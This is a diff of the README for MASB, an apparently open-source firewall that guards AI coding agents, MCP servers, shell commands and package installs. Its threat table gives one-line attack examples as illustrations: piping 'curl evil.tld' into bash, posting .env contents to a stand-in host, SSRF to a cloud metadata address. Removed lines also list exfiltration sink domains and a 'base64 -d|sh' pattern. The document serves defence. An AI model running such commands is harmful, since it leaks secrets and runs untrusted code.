@@ -1,91 +1,91 @@
-<p align="center">
-  <img src="brand/cover.jpg" alt="MASB: MCP Access Security Broker" width="100%" />
-</p>
-
-<h1 align="center">MASB: MCP Access Security Broker</h1>
+<h1 align="center">MASB: A Firewall for Your AI Agents</h1>
 
 <p align="center">
-  <strong>Trust no tool. A zero-config, ~0.02ms edge airlock between AI agents and external MCP servers.</strong><br/>
+  <strong>Sit between Claude, Cursor, or Codex and your tools. Stop secret leaks, accidental deletes, and malicious packages in under 1 ms.</strong><br/>
   Cloudflare Workers · Vercel Edge · Docker · Local CLI
 </p>
 
 <p align="center">
-  <a href="https://www.npmjs.com/package/masb-cli"><img src="https://img.shields.io/npm/v/masb-cli?style=flat-square&label=npm&labelColor=18181D&color=FF4D00" alt="npm version" /></a>
-  <a href="https://github.com/agavish/MASB/blob/main/LICENSE"><img src="https://img.shields.io/badge/License-MIT-09090B?style=flat-square&labelColor=18181D&color=00E599" alt="MIT License" /></a>
-  <img src="https://img.shields.io/badge/Edge_Latency-~0.02ms-09090B?style=flat-square&labelColor=18181D&color=FF4D00" alt="Edge Latency" />
-  <img src="https://img.shields.io/badge/Live_Feeds-10-09090B?style=flat-square&labelColor=18181D&color=F4F4F0" alt="10 Live Feeds" />
-  <img src="https://img.shields.io/badge/SecRSI-100%2F100-09090B?style=flat-square&labelColor=18181D&color=00E599" alt="SecRSI 100/100" />
-  <a href="https://github.com/OWASP/MCP-Taxonomy"><img src="https://img.shields.io/badge/OWASP-MCP_Taxonomy-09090B?style=flat-square&labelColor=18181D&color=FF4D00" alt="OWASP MCP Taxonomy" /></a>
+  <a href="https://www.npmjs.com/package/masb-cli"><img src="https://img.shields.io/npm/v/masb-cli?style=flat-square&logo=npm&logoColor=white&label=npm&color=CB3837" alt="npm version" /></a>
+  <a href="https://github.com/agavish/MASB/blob/main/LICENSE"><img src="https://img.shields.io/badge/License-MIT-111113?style=flat-square" alt="MIT License" /></a>
+  <img src="https://img.shields.io/badge/Latency-%3C1ms-15803D?style=flat-square" alt="Under 1ms Latency" />
+  <img src="https://img.shields.io/badge/Live_CVEs-111+-111113?style=flat-square" alt="111+ Live CVEs" />
+  <img src="https://img.shields.io/badge/OWASP_LLM-10%2F10-15803D?style=flat-square" alt="OWASP LLM 10/10" />
+  <img src="https://img.shields.io/badge/Crypto-NSA_CNSA_2.0-111113?style=flat-square" alt="NSA CNSA 2.0" />
 </p>
 
 <p align="center">
-  <a href="#install-and-deploy"><strong>Install</strong></a> &nbsp;·&nbsp;
-  <a href="#how-it-works"><strong>Architecture &amp; SecRSI</strong></a> &nbsp;·&nbsp;
-  <a href="#why-was-a-tool-call-blocked"><strong>CLI Diagnostics</strong></a> &nbsp;·&nbsp;
-  <a href="#enterprise-sso-and-scim-20"><strong>SSO &amp; SCIM</strong></a> &nbsp;·&nbsp;
+  <a href="#quick-start"><strong>Quick Start</strong></a> &nbsp;·&nbsp;
+  <a href="#for-humans-one-calm-dashboard"><strong>For Humans</strong></a> &nbsp;·&nbsp;
+  <a href="#for-ai-agents-and-developers"><strong>For AI Agents</strong></a> &nbsp;·&nbsp;
+  <a href="#what-masb-stops"><strong>What It Stops</strong></a> &nbsp;·&nbsp;
   <a href="docs/DEPLOYMENT.md"><strong>Docs</strong></a> &nbsp;·&nbsp;
   <a href="CHANGELOG.md"><strong>Changelog</strong></a>
-</p>
-
-<p align="center">
-  <a href="https://github.com/agavish/MASB"><img src="brand/protected-by-masb.svg" alt="Protected by MASB" height="38" /></a>
 </p>
 
 ---
 
 ## Why MASB?
 
-AI coding and operations agents talk directly to third-party MCP servers with your OAuth tokens, files, and internal APIs. A single hijacked npm package or silent mid-session `tools/list` swap compromises every connected agent.
+AI coding agents run with your API keys, SSH keys, database access, and shell. Prompt guardrails break on hidden text, and naive MCP wrappers are blind the moment an agent opens bash or installs a malicious skill or npm/Python package.
 
-MASB sits in front of your MCP servers and LLM APIs as an edge airlock that you deploy once into your own Cloudflare, Vercel, or Docker account. New MCP servers start in non-blocking `dry_run` mode so nothing breaks on day one. Preview what would be blocked, check the Readiness score, and flip to `enforce` (or **MASB-Only Zero-Bypass Mode**) in one click.
+**MASB** enforces deterministic rules at the wire across every protocol your agents touch:
+* **MCP Servers** (`/mcp/*` and local `masb stdio --readonly`)
+* **Google A2A Agents** (`/a2a/*` with `/.well-known/agent.json` SSRF & SHA-384 pinning)
+* **Local Bash & HTTP/TLS-SNI Egress** (`masb proxy` with zero-MITM ClientHello SNI verification)
+* **Agent Skills & Packages** (`masb check-skill`, `masb audit-deps`, `masb safe-install` backed by MASB's 30-minute live threat-intel DB + OSV.dev)
 
-## What You Get
-
-* **Sub-millisecond enforcement (`~0.02ms`):** 10 live threat-intel feeds compile out-of-band into a ~58 KB signed rulepack loaded into O(1) edge RAM. Zero external API calls run on live agent traffic.
-* **Self-improving defense (SecRSI):** Nightly adversarial mutation testing (`npx masb-cli secrsi`) hunts Unicode, Base64, SSRF, SQL, and tool-alias bypasses under a strict `0.0%` false-positive gate.
-* **Anti-Swarm Defense Pack (ARTEX-ready):** Stops autonomous agent swarms with OOB exfil sink blocking (`webhook.site`, `oast.fun`, `interact.sh`, `pipedream.net`), silent bulk-read & error-burst `429` (`Retry-After: 900`) backoff, terse "boring" external 403s, and decoy honeypot tools.
-* **OWASP 10/10 + MCP Security Taxonomy:** Every block, audit log, and SIEM webhook is tagged with `MCP01-MCP10`, root-cause weakness tags (`TOKEN-LEAK`, `SSRF`, `INJ-CMD`, `X-TENANT`, `SHADOW-MCP`), and CWE IDs.
-* **Zero-bypass MASB-Only Mode & Enterprise SSO:** Lock traffic to registered `/mcp/<id>` endpoints with MASB Credential Custody, Okta/Entra/GitHub/Google/CF Access SSO, SCIM 2.0 instant revocation, and hash-chained SIEM streaming.
+New servers start in safe observe-only (**Dry-Run**) mode so nothing breaks on day one.
 
 ---
 
-## Install and Deploy
+## Quick Start
 
-Audit your local setup right now with zero deployment:
-
+### 1. Audit your machine right now (zero deployment)
 ```bash
-npx masb-cli scan          # Audit local mcp.json & SKILL.md for CVEs, secrets & poisoning
-npx masb-cli doctor        # Check which local MCPs route through MASB vs bypassing directly
-npx masb-cli redteam       # Run 10/10 OWASP LLM Top 10 local red-team scorecard
-npx masb-cli secrsi        # Run SecRSI adversarial mutation fuzzer (0% FPR gate)
+npx masb-cli@latest scan          # Audit Claude, Cursor, Codex, OpenClaw, Grok, VS Code, SKILL.md & scripts
+npx masb-cli@latest audit-deps    # Audit package.json, requirements.txt, pyproject.toml & install hooks (Intel + OSV)
+npx masb-cli@latest redteam       # Run 10/10 OWASP LLM Top 10 live red-team scorecard
+npx masb-cli@latest secrsi        # Run SecRSI adversarial mutation fuzzer (100/100, 0% FPR)
 ```
 
+### 2. Protect local tools, bash, and package installs
+```bash
+# Lock any local stdio MCP server to read-only (blocks DROP, INSERT, UPDATE, DELETE, FLUSHALL)
+npx masb-cli@latest stdio --readonly -- npx @modelcontextprotocol/server-postgres
+
+# Guard bash curl/scripts with HTTP secret scrubbing + zero-MITM TLS-SNI verification
+npx masb-cli@latest proxy --port 8788 --allow api.openai.com,api.github.com
+
+# Pre-flight npm/Python packages against live MASB Intel + OSV malware before installing (--ignore-scripts)
+npx masb-cli@latest safe-install npm express
+
+# Deep-audit a skill directory (SKILL.md + scripts/*.sh|py|js) before using it
+npx masb-cli@latest check-skill ./my-skill
+
+# Pin all MCP configs (JSON & TOML) to a Git-committable CNSA 2.0 SHA-384 lockfile
+npx masb-cli@latest lock && npx masb-cli@latest lock --check
+```
+
+### 3. Deploy your own Edge Firewall & Dashboard (60 seconds)
 <details open>
-<summary><strong>Cloudflare Workers (1 command, idempotent updates)</strong></summary>
+<summary><strong>Cloudflare Workers (1 command, preserves existing auth &amp; secrets on updates)</strong></summary>
 
 ```bash
-npx masb-cli deploy --cf masb.yourdomain.ai
+npx masb-cli@latest deploy --cf masb.yourdomain.ai
 ```
 
-Auto-logs in, binds `SHIELD_KV`, prompts for SSO on first install, and **skips the auth wizard while preserving existing secrets** on every future update. Switch IdPs anytime with `npx masb-cli auth --cf masb.yourdomain.ai`.
+Auto-logs in, binds `SHIELD_KV`, runs the interactive SSO wizard on first install (GitHub, Google, Okta, Microsoft Entra ID, Cloudflare Access), and skips auth prompts on every future update.
 
 </details>
 
 <details>
-<summary><strong>Vercel Edge</strong></summary>
+<summary><strong>Vercel Edge, Docker &amp; Homebrew</strong></summary>
 
 ```bash
-npx masb-cli deploy --vercel
-```
+# Vercel Edge
+npx masb-cli@latest deploy --vercel
 
-Pair with Upstash Redis / Vercel KV (`UPSTASH_REDIS_REST_URL`, `UPSTASH_REDIS_REST_TOKEN`) for multi-region state. `vercel.json` schedules `/api/cron/sync-intel` every 15 minutes.
-
-</details>
-
-<details>
-<summary><strong>Docker (GHCR) &amp; Homebrew</strong></summary>
-
-```bash
 # Multi-arch Docker (amd64 + arm64)
 docker run -p 8080:8080 -e ADMIN_TOKEN=secret -e PROXY_API_KEY=dev:key ghcr.io/agavish/masb:latest
 
@@ -95,172 +95,84 @@ brew tap agavish/masb https://github.com/agavish/MASB && brew install masb
 
 </details>
 
-<details>
-<summary><strong>Connect any MCP server (or wrap existing configs automatically)</strong></summary>
-
-Rewrite existing local configs automatically (creates `.masb.bak` backups):
-```bash
-npx masb-cli wrap --proxy https://masb.yourdomain.ai
-```
-
-Or connect manually (`Authorization` passes through untouched in flexible mode, or lives encrypted inside MASB in MASB-Only Mode):
-```json
-{
-  "mcpServers": {
-    "github": {
-      "url": "https://masb.yourdomain.ai/mcp?target=https://api.githubcopilot.com/mcp/",
-      "headers": {
-        "X-MASB-Key": "YOUR_PROXY_API_KEY",
-        "Authorization": "Bearer YOUR_GITHUB_OAUTH_TOKEN"
-      }
-    }
-  }
-}
-```
-
-For local `stdio` subprocesses (`npx` / `uvx`), inspect them inline:
-```bash
-npx masb-cli stdio -- npx @modelcontextprotocol/server-filesystem .
-```
-
-</details>
-
 ---
 
-## How It Works
+## For Humans: One Calm Dashboard
+
+Deploy once and manage every connected MCP server, live threat feed, and audit log in a clean daylight interface.
 
 <p align="center">
-  <img src="brand/how-it-works.svg" alt="MASB 3-Plane Architecture with SecRSI Closed-Loop Self-Improving Defense" width="100%" />
+  <img src="brand/screenshots/overview.png" alt="MASB Dashboard Overview and 1-Click Live Protection Test" width="100%" />
 </p>
 
-* **Plane 1A (Live Threat Intel · 30m sync):** Compiles 10 live feeds out-of-band into a SHA-256 + Ed25519 verified ~58 KB rulepack with a per-feed **Freshness Watchdog** (`intelWatchdog` on `/api/health`).
-* **Plane 1B (SecRSI · Nightly + On-Demand):** Fuzzes MASB against 23+ adversarial evasion mutations and promotes upgrades only through a strict **Blind "Just Better" Gate** (`0.0%` benign FPR, ReDoS-safe, `<1ms` p95).
-* **Plane 2 (Edge Airlock · `~0.02ms`):** Inspects outbound MCP/LLM calls and inbound JSON/SSE responses in O(1) RAM with canonical SHA-256 `tools/list` rug-pull pinning.
-* **Plane 3 (Async Audit, `/admin` & SIEM · `0ms` overhead):** Ships hash-chained audit logs and HMAC webhooks via `waitUntil()` and feeds production signals back into **SecRSI**.
-
 <details>
-<summary><strong>Current threat-intel feeds (10 live sources)</strong></summary>
+<summary><strong>More dashboard views: Servers &amp; Read-Only, Threat Feed, and Activity Log</strong></summary>
 
-* **Google:** [OSV.dev](https://osv.dev) (npm + PyPI MCP/AI CVEs), [OpenSSF Malicious Packages](https://github.com/ossf/malicious-packages) (`MAL-*` npm + PyPI), [deps.dev](https://deps.dev) OpenSSF Scorecard, optional **Google Safe Browsing v4**
-* **Cloudflare:** [1.1.1.2 Security DNS](https://developers.cloudflare.com/1.1.1.1/setup/) malware/phishing oracle
-* **Industry & Government:** [GitHub Security Advisories (GHSA)](https://github.com/advisories), [MITRE ATLAS Software](https://atlas.mitre.org/software), [CISA KEV](https://www.cisa.gov/known-exploited-vulnerabilities-catalog), [FIRST.org EPSS](https://www.first.org/epss/), [Abuse.ch URLhaus &amp; ThreatFox](https://urlhaus.abuse.ch/)
-
-</details>
-
-<details>
-<summary><strong>When is a rulepack or feed rejected?</strong></summary>
-
-Before any remote rulepack enters Edge RAM, `verifyRulepackIntegrity()` rejects it fail-closed if:
-1. **SHA-256 or Ed25519 signature mismatch** (tampered feed or MITM).
-2. **Rollback timestamp** (`generatedAt` older than the currently active rulepack).
-3. **ReDoS hazard** (any regex > 260 chars, invalid syntax, or nested quantifiers).
-4. **Feed spike/drop anomaly:** During live compilation, if a feed's indicator count suddenly spikes `>8x` or collapses `<1/8` against its prior validated count, the anomaly is flagged (`degraded`/`stale`) instead of silently overwriting protection. Two consecutive failures trigger an `INTEL-FEED-STALE` audit event and SIEM webhook.
+<p align="center">
+  <img src="brand/screenshots/mcps.png" alt="MASB MCP Servers, Risk Ranking, and 1-Click Read-Only Lock" width="100%" />
+</p>
+<p align="center">
+  <img src="brand/screenshots/intel.png" alt="MASB Live Threat Intel Feeds and Watchdog" width="100%" />
+</p>
+<p align="center">
+  <img src="brand/screenshots/audit.png" alt="MASB Tamper-Evident Audit Log and Compliance Export" width="100%" />
+</p>
 
 </details>
 
 ---
 
-## Why Was a Tool Call Blocked?
+## For AI Agents and Developers
 
-For a read-only AI agent workflow, bundle the included [`skills/masb/SKILL.md`](skills/masb/SKILL.md) skill so Claude, Cursor, Codex, or Antigravity can explain blocks and check feed health without mutating policies.
+Every CLI command supports `--json` and automatically pulls MASB's ongoing 30-minute updated threat-intel DB (cached in `~/.masb/rulepack-cache.json`, verified by SHA-256, with `--offline` fallback). Every live deployment also serves machine-readable discovery endpoints:
 
-```bash
-npx masb-cli why zotero-mcp-server                       # Explain CVE/malware/taxonomy match & fix
-npx masb-cli why DLP-001 --json                          # Machine-readable OWASP MCP Taxonomy lookup
-npx masb-cli status --url https://masb.yourdomain.ai     # Rulepack version, Feed Watchdog & Auth posture
-npx masb-cli doctor --url https://masb.yourdomain.ai     # Prove local MCPs route via MASB (finds bypasses)
+* `GET /llms.txt` for full agent capability discovery
+* `GET /api/health` for live rulepack version, feed freshness watchdog, and NSA CNSA 2.0 posture
+* `POST /mcp/:upstreamId` and `ALL /a2a/:upstreamId/*` for protected MCP and Google A2A routing
+* `POST /v1/chat/completions` and `POST /v1/messages` for unified LLM gateway protection
+* [`skills/masb/SKILL.md`](skills/masb/SKILL.md) so Claude Code, Cursor, or Codex can explain blocks and run audits safely
+
+**Paste into Claude Code, Cursor, or Codex:**
+```text
+Run "npx masb-cli@latest scan --json" and "npx masb-cli@latest audit-deps --json" to check my MCP servers, skills, and packages against live threat intel, then report any issues.
 ```
 
 ---
 
-## Threats Stopped & Comparison
+## What MASB Stops
 
-<details open>
-<summary><strong>OWASP 2026 LLM, Agentic &amp; MCP Security Taxonomy Coverage (10/10)</strong></summary>
-
-| OWASP 2026 Risk | MCP Taxonomy / Agentic | How MASB Stops It |
+| Attack Vector | Real-World Example | How MASB Stops It |
 | :--- | :--- | :--- |
-| **LLM01 · Prompt Injection** | `MCP03` · `ASI01` | Scans `tools/list` &amp; responses (JSON + SSE, Unicode/homoglyph/bidi/Base64 normalized) + SHA-256 pinning |
-| **LLM02 · Sensitive Info Disclosure** | `MCP01` · `TOKEN-LEAK` | Blocks keys, JWTs, PEMs, DB URIs + redacts before logging + MASB-Only Credential Custody |
-| **LLM03 · Excessive Agency** | `MCP02` · `MCP05` · `INJ-CMD` | Blocks destructive tools, SQL comment-split payloads, `base64 -d\|sh` + SHA-256 HITL Approval Gate |
-| **LLM04 · Supply Chain** | `MCP04` · `SUPPLY-CHAIN` | Blocks OpenSSF `MAL-*` malware, hijacked handles, OSV/GHSA/EPSS/CISA KEV CVEs, URLhaus C2 hosts |
-| **LLM05 · Data &amp; Model Poisoning** | `MCP06` · `ASI06` | Scans memory/KB writes (`LLM04-POISONED-WRITE`) + Session Taint Graph stops lethal-trifecta chains |
-| **LLM06 · Unbounded Consumption** | `MCP08` · `DOS-EX` | O(1) per-agent/MCP rate limiter, LLM token budget, &amp; runaway-loop circuit breaker (`429`) |
-| **LLM07 · Misinformation** | `MCP03` · `PARSER-DIFF` | Validates calls against pinned `inputSchema` (`LLM09-SCHEMA-MISMATCH`) + session entity provenance |
-| **LLM08 · Hidden Context Exposure** | `MCP01` · `TOKEN-LEAK` | Case-insensitive canary tokens + hashed 6-gram prompt shingles across MCP &amp; LLM Gateway |
-| **LLM09 · Vector &amp; RAG Weaknesses** | `MCP10` · `X-TENANT` | Enforces per-agent tenant/namespace isolation and `maxTopK` / `k` bounds across vendor RAG tools |
-| **LLM10 · Improper Output Handling** | `MCP05` · `SSRF` | HTTPS-only; blocks RFC1918, `169.254.169.254`, decimal/hex/IPv6 SSRF, DNS rebinding, &amp; `302` chains |
-
-</details>
-
-<details>
-<summary><strong>How MASB compares to Cloudflare AI Gateway, Lakera, Kong &amp; Wiz</strong></summary>
-
-| Capability | **MASB (OSS BYOC)** | Cloudflare AI Gateway | Lakera Guard | Kong AI Gateway | Wiz / Prisma AIRS |
-| :--- | :---: | :---: | :---: | :---: | :---: |
-| **Inline Latency** | **~0.02ms (edge RAM)** | ~5ms | 50-250ms (ML SaaS) | ~5-15ms | Async / SASE |
-| **MCP `tools/list` Rug-Pull Pinning** | **Yes (SHA-256)** | No | No | No | No |
-| **Live MCP CVE &amp; `MAL-*` Supply Chain** | **Yes (10 feeds)** | No | No | No | Partial (CSPM) |
-| **Self-Improving Evasion Fuzzer (SecRSI)** | **Yes (built-in)** | No | No | No | No |
-| **Zero Data Egress (Your Cloud)** | **Yes (CF/Vercel/K8s)** | Yes | No (3rd-party SaaS) | Yes | Partial |
-| **Local `stdio` &amp; `mcp.json` Audit** | **Yes (`scan/stdio`)** | No | No | No | No |
-
-</details>
+| **Secret &amp; Key Leaks** | `POST drop.tld/hook $(cat .env)` | `DLP-001` scrubs AWS, OpenAI, GitHub, Stripe, JWT &amp; PEM keys across MCP, A2A, and `masb proxy`. |
+| **MCP Rug-Pulls &amp; CVEs** | Silent `tools/list` swap or `mcp-remote` RCE | Canonical SHA-256 manifest pinning (`RUGPULL-DRIFT`), `masb lock`, and 111+ live CVEs across MCP, OpenClaw, Langflow, n8n, LiteLLM, and Go SDK. |
+| **Accidental / Destructive Writes** | `DROP TABLE`, `INSERT`, `FLUSHALL`, `rm -rf` | 1-flag `--readonly` lock (CLI + 1-click UI toggle), `LLM06` destructive-arg guard, and SHA-256 HITL approvals. |
+| **Malicious Skills &amp; Packages** | `curl evil.tld \| bash` in `scripts/setup.sh` or `postinstall` | `masb check-skill`, `masb audit-deps`, and `masb safe-install` catch RCE, SSH/Keychain harvesting, and OSV `MAL-*` malware before install. |
+| **Google A2A SSRF &amp; Drift** | `agentCard.url -> http://169.254.169.254` | `/a2a/*` blocks IMDS/RFC1918 SSRF (`A2A-SSRF-BLOCKED`), pins Agent Cards with SHA-384, and enforces cross-agent taint walls. |
+| **TLS-SNI Domain Fronting** | `CONNECT api.openai.com:443` with SNI `evil.tld` | `masb proxy` parses TLS ClientHello SNI with zero MITM certs and drops mismatches with 0 bytes sent upstream. |
+| **Agent Swarms &amp; Log Poisoning** | Bulk-read enumeration &amp; CWE-117 SOC triage evasion | `SWARM-ENUM` (`429 Retry-After: 900`), decoy honeypot tools, terse external 403s, and `LOG-INJECTION-ATTEMPT` quarantine. |
 
 ---
 
-## MASB at Enterprise Scale
+## Enterprise Security &amp; Cryptography
 
-<details open>
-<summary><strong>Live Control Plane views (16-server MCP fleet, 0.02ms avg latency, real-time CVE blocks)</strong></summary>
-
-<p align="center">
-  <img src="brand/screenshots/01-enterprise-overview.png" alt="MASB Enterprise Overview: Live Topology, 0.03ms p95 Latency, and Real-Time CVE Impact" width="100%" />
-</p>
-<p align="center">
-  <img src="brand/screenshots/02-enterprise-mcps.png" alt="MASB Enterprise MCP Fleet: Auto-Discovered Servers, Connected Agents, and Risk Ranking" width="100%" />
-</p>
-<p align="center">
-  <img src="brand/screenshots/03-enterprise-intel.png" alt="MASB Threat Intel Center: 109 In-Memory Indicators, Active Campaigns, and Exposure Mapping" width="100%" />
-</p>
-<p align="center">
-  <img src="brand/screenshots/04-enterprise-audit.png" alt="MASB Audit Log and SIEM: 0.02ms CVE/DLP Blocks, SCIM Offboarding, and Datadog/Splunk/Sentinel Streaming" width="100%" />
-</p>
-
-</details>
+* **NSA CNSA 2.0 Post-Quantum Ready:** `ML-DSA-87` (FIPS 204) hybrid rulepack verification, `ML-KEM-1024` (FIPS 203) + `AES-256-GCM` envelopes, `HMAC-SHA-384` session cookies, and dual SHA-256 + SHA-384 audit hash chains.
+* **Enterprise SSO &amp; SCIM 2.0:** Okta, Microsoft Entra ID, Google Workspace, GitHub, and Cloudflare Access with `HttpOnly; Secure; SameSite=Strict` sessions, OIDC `nonce` replay protection, hashed scoped agent keys (`masb_ak_*`), and instant SCIM offboarding.
+* **1-Click Compliance Export:** `GET /api/admin/compliance-report` maps live posture to NIST AI RMF 1.0, ISO/IEC 42001, EU AI Act, OWASP LLM/MCP Top 10, MITRE ATT&amp;CK v20 + ATLAS, and NSA CNSA 2.0.
 
 ---
 
-## Enterprise SSO and SCIM 2.0
-
-The `/admin` Control Plane is server-gated with `HttpOnly; Secure; SameSite=Strict` signed session cookies, server-side `jti` revocation on logout, global `POST /api/admin/sessions/revoke-all`, 30-minute rolling idle timeout (8h hard max), 5-fail `429` brute-force lockout, canonical `PUBLIC_ORIGIN`, and optional `REQUIRE_ADMIN_MFA=true` (`amr` check).
-
-<p align="center">
-  <img src="https://img.shields.io/badge/Okta-09090B?style=for-the-badge&logo=okta&logoColor=007DC1" alt="Okta" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/Microsoft_Entra_ID-09090B?style=for-the-badge&logo=microsoftazure&logoColor=0078D4" alt="Microsoft Entra ID" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/Google_Workspace-09090B?style=for-the-badge&logo=google&logoColor=F4F4F0" alt="Google Workspace" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/GitHub-09090B?style=for-the-badge&logo=github&logoColor=F4F4F0" alt="GitHub" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/Cloudflare_Access-09090B?style=for-the-badge&logo=cloudflare&logoColor=F38020" alt="Cloudflare Access" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/Vercel_Passport-09090B?style=for-the-badge&logo=vercel&logoColor=F4F4F0" alt="Vercel Passport" height="34" />&nbsp;
-  <img src="https://img.shields.io/badge/SCIM_2.0-09090B?style=for-the-badge&logo=openid&logoColor=00E599" alt="SCIM 2.0" height="34" />
-</p>
-
----
-
-## Verification and Documentation
+## Verification &amp; Documentation
 
 ```bash
-npm run verify                                     # Typecheck + CLI + Rulepack + 27 tests + 40 OWASP + 200 attacks + 12 Anti-Swarm evals
-npm run secrsi -- --fail-on-bypass                 # Run SecRSI adversarial mutation fuzzer (100/100, 0% FPR)
-npm run eval:swarm                                 # Run 12-case ARTEX / Agent-Swarm defense eval suite
-npm run intel:compile -- --live                    # Pull all 10 live threat-intel feeds with anomaly & freshness watchdog
+npm run verify                       # Typecheck + CLI + Rulepack + 36 tests + 40 OWASP + 200 attacks + 16 Anti-Swarm evals
+npm run secrsi -- --fail-on-bypass   # Run SecRSI adversarial mutation fuzzer (100/100, 0% FPR)
+npm run intel:compile -- --live      # Pull all 10 live threat-intel feeds (111+ CVEs, OSV, CISA KEV, EPSS, MITRE ATLAS)
 ```
 
 | Guide | What's Inside |
 | :--- | :--- |
-| [**Deployment, SSO &amp; SCIM 2.0**](docs/DEPLOYMENT.md) | Cloudflare Workers, Vercel Edge, Okta, Entra ID, session hardening, and SIEM streaming |
-| [**Architecture, SecRSI &amp; Latency**](docs/ARCHITECTURE.md) | 3-plane architecture, SecRSI closed loop, O(1) edge engine, SHA-256/Ed25519 rulepacks |
-| [**Threat Intel &amp; Watchdog**](docs/THREAT_INTEL_AND_RULES.md) | Managed rule templates, OWASP MCP Taxonomy tags, Feed Freshness Watchdog |
-| [**Dry-Run &amp; Sandbox**](docs/DRY_RUN_AND_SANDBOX.md) | Zero-risk rollout, Readiness Check, and zero-pollution attack simulator |
-| [**Security &amp; Threat Model**](docs/SECURITY.md) | OWASP MCP Top 10 &amp; Taxonomy coverage, MASB-Only Mode, SSRF/DNS rebinding |
-| [**Agent Skill (`skills/masb/SKILL.md`)**](skills/masb/SKILL.md) · [**`llms.txt`**](llms.txt) | Read-only agent skill and machine-readable endpoint manifest |
+| [docs/ARCHITECTURE.md](docs/ARCHITECTURE.md) | 3-plane edge + local architecture, CaMeL taint graph, and zero-bypass routing |
+| [docs/DEPLOYMENT.md](docs/DEPLOYMENT.md) | Cloudflare Workers, Vercel Edge, Docker, SSO, and SCIM 2.0 setup |
+| [docs/SECURITY.md](docs/SECURITY.md) | Threat model, CNSA 2.0 cryptography, and vulnerability disclosure |
+| [docs/THREAT_INTEL_AND_RULES.md](docs/THREAT_INTEL_AND_RULES.md) | 10 live feeds, anomaly watchdog, and OWASP MCP01-MCP10 / MITRE mapping |
+| [CHANGELOG.md](CHANGELOG.md) | Full release history |
